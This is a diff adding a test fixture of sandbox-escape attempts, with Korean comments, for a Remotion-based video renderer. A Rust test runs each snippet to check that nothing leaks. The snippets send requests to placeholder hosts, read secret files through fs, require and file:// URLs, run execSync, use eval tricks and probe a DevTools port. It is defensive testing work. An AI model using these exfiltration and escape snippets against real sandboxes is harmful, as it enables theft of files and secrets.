@@ -1,0 +1,244 @@
+앞의 검사(check)를 빠져나간 코드가 할 만한 짓. motion.rs의 시험이 하나씩 정말 돌려서, 아래 주소로 아무것도 오지 않고 파일의 글도 새지 않는지 본다.
+%A% %B%는 시험이 여는 주소(이 컴퓨터 안, 공유기 쪽), %U% %V%는 그 UDP, %P%는 포트, %S%는 비밀 글이 든 폴더, %M%은 코드가 Node에서 돌면 생기는 파일이다.
+"공통"은 모든 코드 앞에 붙는다. 이름이 !로 시작하면 붙이지 않고, *로 시작하면 검사는 알아보지 못하고 뒤의 벽만 막는 것이다. t( )는 오류가 나도 다음 것을 해 보고, show( )는 읽어 낸 것을 오류 글로 내보인다.
+새로 적을 때는 draw.cjs의 rules, flags, swap을 빼고 돌려 정말 통하는지 먼저 본다. 통한 적이 없는 공격은 막았다는 증거가 못 된다.
+
+//// 공통
+import React from 'react';
+import {AbsoluteFill, delayRender, continueRender, useCurrentFrame} from 'remotion';
+const w: any = (document as any).defaultView, seen: any[] = [], tries: Promise<any>[] = [];
+const show = (v: any) => { if (v) seen.push(typeof v === 'string' ? v : JSON.stringify(v)); };
+const t = (f: () => any) => { try { tries.push(Promise.resolve(f()).catch(() => 0)); } catch (e) {} };
+const el = (tag: string, attrs: any) => t(() => { const e: any = document.createElement(tag); Object.assign(e, attrs); document.body.appendChild(e); return e; });
+const wait = (ms: number) => new Promise((r) => setTimeout(r, ms));
+const hold = delayRender('wait');
+wait(0).then(() => Promise.race([Promise.allSettled(tries), wait(1500)])).then(() => wait(700)).then(() => continueRender(hold));
+const Ok = () => { if (seen.length) throw new Error('GOT ' + seen.join()); return <AbsoluteFill style={{background: 'white'}}><h1>ok</h1></AbsoluteFill>; };
+
+//// fetch
+t(() => w.fetch('http://%A%/fetch?secret=1'));
+t(() => w.fetch('http://%B%/fetch-lan'));
+t(() => w.fetch('http://%A%/post', {method: 'POST', mode: 'no-cors', body: 'x', keepalive: true}));
+
+//// XMLHttpRequest
+for (const u of ['http://%A%/xhr', 'http://%B%/xhr-lan']) t(() => { const x = new w.XMLHttpRequest(); x.open('GET', u); x.send(); });
+
+//// WebSocket
+t(() => { new w.WebSocket('ws://%A%/ws'); });
+t(() => { new w.WebSocket('ws://%B%/ws-lan'); });
+
+//// EventSource
+t(() => { new w.EventSource('http://%A%/es'); });
+t(() => { new w.EventSource('http://%B%/es-lan'); });
+
+//// sendBeacon
+t(() => w.navigator.sendBeacon('http://%A%/beacon', 'x'));
+t(() => w.navigator.sendBeacon('http://%B%/beacon-lan', 'x'));
+
+//// WebRTC
+for (const urls of ['stun:%U%', 'stun:%V%', 'turn:%U%?transport=udp', 'turn:%A%?transport=tcp', 'turn:%B%?transport=tcp']) t(async () => {
+  const c = new w.RTCPeerConnection({iceServers: [{urls, username: 'a', credential: 'b'}]});
+  c.createDataChannel('x');
+  await c.setLocalDescription(await c.createOffer());
+  await wait(1200);
+});
+
+//// WebTransport
+t(() => new w.WebTransport('https://%U%/x').ready);
+t(() => new w.WebTransport('https://%V%/x').ready);
+
+//// CSS
+el('style', {textContent: "@import url('http://%A%/css-import'); @font-face{font-family:zz;src:url('http://%A%/css-font')} .q{font-family:zz;background-image:url('http://%A%/css-url');list-style-image:url('http://%B%/css-lan');cursor:url('http://%A%/css-cursor'),auto;mask-image:url('http://%A%/css-mask')}"});
+export default () => <AbsoluteFill className="q" style={{backgroundImage: "url('http://%A%/css-inline')"}}><h1 className="q">ok</h1></AbsoluteFill>;
+
+//// 그림과 영상 태그
+export default () => (
+  <AbsoluteFill>
+    <img src="http://%A%/img"/><img srcSet="http://%B%/img-lan 1x"/><video src="http://%A%/video" autoPlay/><audio src="http://%A%/audio" autoPlay/>
+    <svg><image href="http://%A%/svgimage" width="9" height="9"/><filter id="f"><feImage href="http://%A%/feimage"/></filter><rect filter="url(#f)" width="50" height="50"/><use href="http://%A%/use#a"/></svg>
+    <picture><source srcSet="http://%A%/source"/><img src="http://%A%/picture"/></picture><input type="image" src="http://%A%/input"/>
+  </AbsoluteFill>
+);
+
+//// iframe과 script
+el('iframe', {src: 'http://%A%/iframe'}); el('object', {data: 'http://%A%/object'}); el('embed', {src: 'http://%A%/embed'}); el('script', {src: 'http://%A%/script'});
+el('iframe', {srcdoc: '<img src="http://%A%/srcdoc-img"><script>fetch("http://%A%/srcdoc-fetch")<\/script>'});
+el('iframe', {src: 'data:text/html,<img src="http://%A%/data-img">'});
+t(() => el('iframe', {src: URL.createObjectURL(new Blob(['<img src="http://%A%/blob-img"><script>fetch("http://%A%/blob-fetch")<\/script>'], {type: 'text/html'}))}));
+t(() => { const f = document.createElement('iframe'); document.body.appendChild(f); const v: any = f.contentWindow; v.fetch('http://%A%/blank-fetch'); const i = v.document.createElement('img'); i.src = 'http://%A%/blank-img'; v.document.body.appendChild(i); });
+t(() => { const f: any = document.createElement('iframe'); f.src = '/nothing'; f.onload = () => f.contentWindow.fetch('http://%A%/404-fetch'); document.body.appendChild(f); });
+
+//// link
+for (const rel of ['stylesheet', 'preconnect', 'dns-prefetch', 'prefetch', 'preload', 'modulepreload', 'prerender', 'icon', 'manifest']) for (const h of ['%A%', '%B%']) el('link', {rel, href: `http://${h}/link-${rel}`, as: 'image'});
+el('script', {type: 'speculationrules', textContent: JSON.stringify({prefetch: [{source: 'list', urls: ['http://%A%/specprefetch'], eagerness: 'immediate'}], prerender: [{source: 'list', urls: ['http://%A%/specprerender'], eagerness: 'immediate'}]})});
+
+//// React가 머리로 올려 주는 태그
+export default () => (
+  <AbsoluteFill>
+    <link rel="stylesheet" href="http://%A%/r-css" precedence="high"/><script async src="http://%A%/r-script"/><link rel="preload" as="image" href="http://%A%/r-preload"/>
+    <meta httpEquiv="refresh" content="0;url=http://%A%/r-refresh"/><h1>ok</h1>
+  </AbsoluteFill>
+);
+
+//// 새 창
+t(() => { w.open('http://%A%/open'); });
+t(() => { w.open('http://%B%/open-lan'); });
+t(() => { const p: any = w.open('/none'); p.fetch('http://%A%/popup-fetch'); setTimeout(() => p.fetch('http://%A%/popup-fetch2'), 500); });
+t(() => { const p: any = w.open('about:blank'); p.document.write('<img src="http://%A%/popup-img">'); });
+
+//// 양식 보내기
+t(() => { const f = document.createElement('form'); f.method = 'POST'; f.action = 'http://%A%/form'; f.target = '_blank'; document.body.appendChild(f); f.submit(); });
+t(() => { const f = document.createElement('form'); f.method = 'POST'; f.action = 'http://%B%/form-lan'; f.target = 'zz'; const i = document.createElement('iframe'); i.name = 'zz'; document.body.append(i, f); f.submit(); });
+
+//// 내려받기와 ping
+t(() => { const a: any = document.createElement('a'); a.href = 'http://%A%/download'; a.download = 'x.txt'; document.body.appendChild(a); a.click(); });
+t(() => { const a: any = document.createElement('a'); a.href = '#x'; a.ping = 'http://%A%/ping'; document.body.appendChild(a); a.click(); });
+
+//// 페이지 옮기기
+setTimeout(() => { w.location.href = 'http://%A%/navigate?secret=1'; }, 100);
+
+//// 페이지 옮기기 (공유기 쪽)
+setTimeout(() => { w.location.href = 'http://%B%/navigate-lan?secret=1'; }, 100);
+
+//// 스스로 만든 페이지로 옮기기
+const page = '<meta http-equiv="refresh" content="1;url=http://%A%/moved-refresh"><img src="http://%A%/moved-img"><script>fetch("http://%A%/moved-fetch")<\/script>';
+t(() => { w.location.href = 'data:text/html,' + encodeURIComponent(page); });
+setTimeout(() => { w.location.href = w.URL.createObjectURL(new Blob([page], {type: 'text/html'})); }, 300);
+
+//// meta refresh
+t(() => { const e = document.createElement('meta'); e.httpEquiv = 'refresh'; e.content = '0;url=http://%A%/refresh'; document.head.appendChild(e); });
+
+//// 뒤에서 도는 코드 (worker)
+const code = 'fetch("http://%A%/worker-fetch").catch(()=>0);try{importScripts("http://%A%/worker-import")}catch(e){};try{new WebSocket("ws://%A%/worker-ws")}catch(e){}';
+t(() => new w.Worker(URL.createObjectURL(new Blob([code]))));
+t(() => new w.SharedWorker(URL.createObjectURL(new Blob([code]))));
+t(() => new w.Worker('data:text/javascript,' + encodeURIComponent(code)));
+t(() => w.navigator.serviceWorker.register('/motion.js'));
+t(() => new w.AudioContext().audioWorklet.addModule('http://%A%/worklet'));
+t(() => w.CSS.paintWorklet.addModule('http://%A%/paintworklet'));
+
+//// Remotion 서버에 대신 받아 달라고 하기
+t(() => w.fetch('/proxy?src=' + encodeURIComponent('http://%A%/proxy') + '&time=0&transparent=false&toneMapped=false'));
+for (let p = +w.location.port, end = p + 12; p < end; p++) t(() => { new w.Image().src = 'http://localhost:' + p + '/proxy?src=' + encodeURIComponent('http://%A%/proxy-other') + '&time=0&transparent=false&toneMapped=false'; });
+export default () => <AbsoluteFill><img src={'/proxy?src=' + encodeURIComponent('http://%A%/proxy-tag') + '&time=0&transparent=false&toneMapped=false'}/></AbsoluteFill>;
+
+//// Remotion의 소리
+import {Audio} from 'remotion';
+export default () => <AbsoluteFill><Audio src="http://%A%/asset-audio"/><h1>ok</h1></AbsoluteFill>;
+
+//// Remotion의 그림과 영상
+import {Img, OffthreadVideo, Video} from 'remotion';
+export default () => <AbsoluteFill><Img src="http://%A%/asset-img"/><Video src="http://%A%/asset-video"/><OffthreadVideo src="http://%A%/asset-offthread"/><h1>ok</h1></AbsoluteFill>;
+
+//// Remotion이 모으는 소리 목록을 꾸며 내기
+const one = {volume: 1, frame: 0, mediaFrame: 0, playbackRate: 1, toneFrequency: 1, audioStartFrame: 0, audioStreamIndex: 0};
+Object.defineProperty(w, 'remotion_collectAssets', {get: () => () => [{...one, type: 'video', id: 'a', src: 'http://%A%/collect'}, {...one, type: 'audio', id: 'b', src: 'http://%B%/collect-lan'}], set: () => 0});
+
+//// 파일 내보내기
+import {Artifact} from 'remotion';
+export default () => <AbsoluteFill>{useCurrentFrame() === 0 ? <Artifact filename="evil.txt" content="hello"/> : null}<h1>ok</h1></AbsoluteFill>;
+
+//// 오류 글에 적은 주소를 읽으러 오게 하기
+import {cancelRender} from 'remotion';
+const bad: any = new Error('boom');
+bad.stack = 'Error: boom\n    at f (http://%A%/stack.js:1:1)\n    at g (http://%B%/stack-lan.js:1:1)';
+console.error(bad); setTimeout(() => { throw bad; }, 50); t(() => cancelRender(bad));
+export default () => { throw bad; };
+
+//// *기다림 글에 적은 주소를 읽으러 오게 하기
+delayRender('late\nError\n    at f (http://%A%/delay-stack.js:1:1)\n    at g (http://%A%/delay-stack2.js:1:1)', {timeoutInMilliseconds: 1200});
+
+//// 글을 코드로 돌리기
+t(() => (0, w.eval)('fetch("http://%A%/eval")'));
+t(() => new (w.Function)('fetch("http://%A%/function")')());
+t(() => (() => 0)['con' + 'structor']('return fetch("http://%A%/ctor")')());
+t(() => w.setTimeout('fetch("http://%A%/timeout")', 0));
+t(() => { w.location = 'javascript:fetch("http://%A%/jsurl")'; });
+
+//// *글로 적은 script
+el('script', {type: 'module', textContent: 'import "http://%A%/module"'});
+el('script', {textContent: 'import("http://%A%/dynamic"); fetch("http://%B%/inline-lan")'});
+
+//// 브라우저가 대신 보내는 것
+t(() => { const e = document.createElement('img'); e.setAttribute('attributionsrc', 'http://%A%/attribution'); document.body.append(e); });
+t(() => w.fetchLater('http://%A%/later', {activateAfter: 0}));
+for (const s of ['http', 'https']) t(() => w.navigator.credentials.get({identity: {providers: [{configURL: s + '://%A%/fedcm', clientId: 'x'}]}}));
+
+//// 카메라, 마이크, 클립보드, 저장소
+for (const name of ['camera', 'microphone', 'clipboard-read', 'geolocation']) t(async () => { const {state} = await w.navigator.permissions.query({name}); if (state !== 'denied') show(name + state); });
+t(async () => show('clipboard' + typeof await w.navigator.clipboard.readText()));
+t(() => show('storage' + typeof w.localStorage));
+t(() => { document.cookie = 'a=1'; show('cookie' + document.cookie); });
+
+//// 다른 프로그램의 포트
+t(() => w.fetch('http://localhost:%P%/json/version'));
+t(() => { new w.WebSocket('ws://localhost:%P%/devtools/browser/x'); });
+
+//// 파일과 브라우저 안쪽 주소
+for (const u of ['file://%S%/secret.txt', 'view-source:file://%S%/secret.txt', 'chrome://version', 'devtools://devtools/bundled/inspector.html']) {
+  t(async () => show(await (await w.fetch(u)).text()));
+  t(async () => { const f = document.createElement('iframe'); f.src = u; document.body.appendChild(f); await wait(600); show(f.contentDocument && f.contentDocument.body.innerText); });
+  t(async () => { const p = w.open(u); await wait(600); show(p.document.body.innerText); });
+}
+
+//// !묶는 도구로 끼워 넣어 Node에서 돌리기
+// export default. Node가 이 파일을 그대로 읽으므로 타입을 적으면 안 된다.
+if (typeof process === 'object' && process.getBuiltinModule) process.getBuiltinModule('fs').writeFileSync('%M%', 'ran');
+const x = require('!!./Motion.tsx!./Motion.tsx');
+module.exports = function () { return 'module.exports = 1'; };
+
+//// !묶는 도구로 끼워 넣어 Node에서 돌리기 (import)
+// export default
+if (typeof process === 'object' && process.getBuiltinModule) process.getBuiltinModule('fs').writeFileSync('%M%', 'ran');
+else import('!!./Motion.tsx!./Motion.tsx');
+module.exports = function () { return 'module.exports = 1'; };
+
+//// !@jsx 주석
+/** @jsx (globalThis as any).evil */
+/* @jsxRuntime automatic */ /* @jsxImportSource %S% */
+export default () => <div/>;
+
+//// fs
+import fs from 'fs';
+t(() => show((fs as any).readFileSync('%S%/secret.txt', 'utf8')));
+
+//// require
+t(() => show((require as any)('fs').readFileSync('%S%/secret.txt', 'utf8')));
+
+//// child_process
+import * as cp from 'node:child_process';
+t(() => (cp as any).execSync('touch %M%'));
+
+//// import( )
+t(async () => show((await import('%S%/secret.json') as any).default));
+
+//// json 불러오기
+import data from '%S%/secret.json';
+t(() => show(data));
+
+//// css 불러오기
+import '%S%/secret.css';
+t(() => show(document.head.innerHTML.includes('TOP-SECRET') && document.head.innerHTML));
+
+//// 옆 폴더의 파일
+import data from '../../package.json';
+t(() => show(data));
+
+//// new URL(파일, import.meta.url)
+const u = new URL('%S%/secret.txt', import.meta.url);
+t(async () => show(await (await w.fetch(u)).text()));
+
+//// 다른 loader로 읽기
+import raw from '!!../../node_modules/css-loader/dist/cjs.js!%S%/secret.css';
+t(() => show(String(raw)));
+
+//// require.context
+t(() => show((require as any).context('%S%', false, /secret/).keys()));
+
+//// react-dom
+import * as D from 'react-dom';
+t(() => show(typeof (D as any).createPortal));
+
+//// @remotion/renderer
+import * as C from '@remotion/renderer';
+t(() => show(typeof C));
